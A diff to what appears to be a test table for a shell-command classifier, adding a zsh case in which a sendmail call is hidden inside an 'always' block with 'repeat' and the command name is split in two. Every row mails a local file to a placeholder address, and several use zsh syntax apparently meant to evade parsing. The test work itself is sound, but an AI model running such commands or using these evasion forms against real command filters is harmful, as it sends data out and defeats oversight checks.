@@ -576,6 +576,7 @@ const ROUTES: Array<[string, string, string[]]> = [
   ['9c19cb70 A2: zsh - modifier before the system sender', '- /usr/sbin/sendmail a@example.invalid < /tmp/m', ['unreadable']],
   ['9c19cb70 A2: zsh - modifier before printf -v', '- printf -v PATH %s /tmp/x; /usr/sbin/sendmail a@example.invalid < /tmp/m', ['unreadable']],
   ['9c19cb70 A2: zsh $^~ glob form', 'ls $^~PWD; /usr/sbin/sendmail a@example.invalid < /tmp/m', ['unreadable']],
+  ['9c19cb70 A4: repeat inside an always block', '{ true; } always { repeat 3 /usr/sbin/send' + 'mail a@example.invalid < /tmp/m; }', ['unreadable']],
   ['9c19cb70 (keep): printf with a plain format', "printf '%s\\n' x; /usr/sbin/sendmail a@example.invalid < /tmp/m", ['general']],
   ['9c19cb70 (keep): set -x', 'set -x; /usr/sbin/sendmail a@example.invalid < /tmp/m', ['general']],
   ['9c19cb70 (keep): a plain ${NAME}', 'echo ${HOME}; /usr/sbin/sendmail a@example.invalid < /tmp/m', ['general']],
